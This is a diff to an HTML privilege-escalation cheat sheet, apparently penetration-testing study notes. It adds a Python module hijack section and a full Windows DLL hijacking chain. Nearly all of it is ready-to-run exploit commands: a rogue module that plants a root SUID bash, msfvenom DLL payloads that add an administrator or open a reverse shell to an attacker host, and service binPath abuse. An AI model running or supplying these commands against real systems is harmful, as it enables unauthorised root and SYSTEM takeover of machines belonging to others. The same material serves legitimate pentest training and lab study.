@@ -256,6 +256,18 @@ gdb -nx -ex &#x27;python import os; os.setuid(0)&#x27; -ex &#x27;!sh&#x27; -ex q
 <p><strong>Detect:</strong> a SUID/cron/sudo program calls another command by name (find out via <code>strings</code> / <code>ltrace -f ./bin</code>).</p>
 <p><strong>Exploit:</strong> <code>echo &#x27;/bin/bash -p&#x27; &gt; /tmp/service; chmod +x /tmp/service; export PATH=/tmp:$PATH</code>, then trigger the parent program.</p>
 <p><strong>Verify:</strong> the parent runs your fake as root.</p>
+<h3 id="v6-[linux-python-hijack]-python-library-module-hijack-the-path-trick-for-python">[LINUX-PYTHON-HIJACK]  Python library / module hijack (the PATH trick for python)<a class="anchor" href="#v6-[linux-python-hijack]-python-library-module-hijack-the-path-trick-for-python">#</a></h3>
+<p><strong>What it is:</strong> a root cron/sudo/SUID-ish job runs a <strong>python script</strong>, and python imports modules from the <strong>script&#x27;s own directory first</strong>, then from writable <code>site-packages</code>, then <code>$PYTHONPATH</code>. If any of those is writable, drop a malicious module with the <strong>same name</strong> as something the script imports → your code runs as root on the next run.</p>
+<p><strong>Detect:</strong> a root-run <code>*.py</code> (seen via <code>pspy</code>, cron, or <code>sudo -l</code>). Check where it imports from and what&#x27;s writable:</p>
+<pre><code>ls -la &lt;dir-of-the-script&gt;                      # can you write a .py next to it?
+python3 -c &#x27;import sys; print(sys.path)&#x27;        # the import search order
+find / -writable -name &#x27;*.py&#x27; 2&gt;/dev/null ; find / -perm -o+w -type d 2&gt;/dev/null | grep -i python</code></pre>
+<p><strong>Exploit:</strong> say the root script does <code>import requests</code> (or any module) and its folder / a <code>site-packages</code> dir is writable:</p>
+<pre><code># create a file named exactly like the imported module, earlier in sys.path:
+echo &#x27;import os; os.system(&quot;cp /bin/bash /tmp/rb; chmod +s /tmp/rb&quot;)&#x27; &gt; &lt;writable-path&gt;/requests.py
+# wait for the root job → /tmp/rb -p   (euid=0)</code></pre>
+<p>Also check **<code>$PYTHONPATH</code> in <code>sudo -l</code> env_keep** (like LD_PRELOAD but for python): <code>sudo PYTHONPATH=/tmp &lt;allowed-python-cmd&gt;</code>.</p>
+<p><strong>Verify:</strong> your module runs as root. <strong>Related:</strong> same idea as <code class="tag">[LINUX-PATH]</code> and <code class="tag">[LINUX-LD-LIBRARY]</code>.</p>
 <h2 id="v6-[linux-wildcard]-wildcard-injection">[LINUX-WILDCARD]  wildcard injection<a class="anchor" href="#v6-[linux-wildcard]-wildcard-injection">#</a></h2>
 <p>A cron/script runs <code>tar czf backup.tar.gz *</code> (or <code>chown *</code>, <code>rsync *</code>) in a folder you can write to. Because <code>*</code> expands to the filenames, you plant files whose names are actually command-line options:</p>
 <pre><code>cd &lt;dir&gt;
@@ -382,9 +394,19 @@ cmdkey /list &amp; dir C:\ &amp; net user
 <li><strong>Unquoted service path:</strong> <code>wmic service get name,pathname,startmode | findstr /i &quot;auto&quot; | findstr /i /v &quot;c:\windows\\&quot;</code> → a path with spaces, no quotes, and a writable folder along the way. <strong>Exploit:</strong> place <code>C:\Program.exe</code> (in the writable segment) → restart the service → it runs as the service account.</li>
 <li><strong>Writable service binary:</strong> <code>sc qc &lt;svc&gt;</code>; if you can overwrite the EXE → replace it with your payload → restart. <code>sc config &lt;svc&gt; binPath= &quot;C:\temp\rev.exe&quot;</code> (if you can change config) then <code>sc start &lt;svc&gt;</code>.</li>
 <li><strong>Weak service config permissions:</strong> <code>sc config &lt;svc&gt; binPath= &quot;cmd /c net localgroup administrators &lt;you&gt; /add&quot;</code> → <code>sc stop/start</code>.</li>
-<li><strong>DLL hijacking:</strong> a service loads a missing DLL from a writable folder → drop a malicious DLL <code class="tag">[LOOK-UP]</code>.</li>
+<li><strong>DLL hijacking:</strong> a service (or privileged app) tries to load a DLL that is <strong>missing</strong> or sits in a <strong>writable</strong> folder earlier in the search order → your DLL runs as the service account. Full chain:</li>
 </ul>
-<p><strong>Verify:</strong> a new admin / SYSTEM shell after the restart. <strong>Troubleshoot:</strong> you need restart rights (<code>sc start</code> denied → does it auto-restart, or can you <code>shutdown /r</code>?); <code>binPath=</code> needs a space after the <code>=</code>.</p>
+<p>  <code></code>`</p>
+<p>  1) FIND the missing/hijackable DLL — watch what the service loads with Procmon (filter: Result = &quot;NAME NOT FOUND&quot;,</p>
+<p>     Path ends &quot;.dll&quot;) on a lab copy; or PowerUp:  Find-ProcessDLLHijack / Find-PathDLLHijack</p>
+<p>     (writable dir on the system PATH = any app loading a bare-name DLL is hijackable).</p>
+<p>  2) BUILD the DLL (payload in DllMain, e.g. add an admin or run a reverse shell):</p>
+<p>     msfvenom -p windows/x64/exec CMD=&quot;net localgroup administrators &lt;you&gt; /add&quot; -f dll -o hijack.dll</p>
+<p>     (or -p windows/x64/shell_reverse_tcp LHOST=&lt;KALI&gt; LPORT=443 -f dll)</p>
+<p>  3) DROP it as the exact name in the writable folder the service checks first, then restart the service (or reboot).</p>
+<p>  <code></code>`</p>
+<p>  <strong>DLL proxying</strong> (when the app NEEDS the DLL&#x27;s real exports to keep working): build a DLL that forwards all exports to the real one AND runs your payload — so the app doesn&#x27;t crash. Generate with <code>SharpDllProxy</code> / <code>DLLSideLoader</code>, or <code>#pragma comment(linker, &quot;/export:...&quot;)</code> forwarders. Use this when a plain hijack breaks the program.</p>
+<p><strong>Verify:</strong> a new admin / SYSTEM shell after the restart. <strong>Troubleshoot:</strong> you need restart rights (<code>sc start</code> denied → does it auto-restart, or can you <code>shutdown /r</code>?); <code>binPath=</code> needs a space after the <code>=</code>; match the DLL architecture (x64 vs x86) to the target process.</p>
 <h2 id="v6-[windows-registry]-registry-based">[WINDOWS-REGISTRY]  registry-based<a class="anchor" href="#v6-[windows-registry]-registry-based">#</a></h2>
 <ul>
 <li><strong>AlwaysInstallElevated:</strong> if both <code>HKLM</code> and <code>HKCU</code> have <code>...\Installer\AlwaysInstallElevated = 1</code>, any <code>.msi</code> you install runs as SYSTEM.</li>
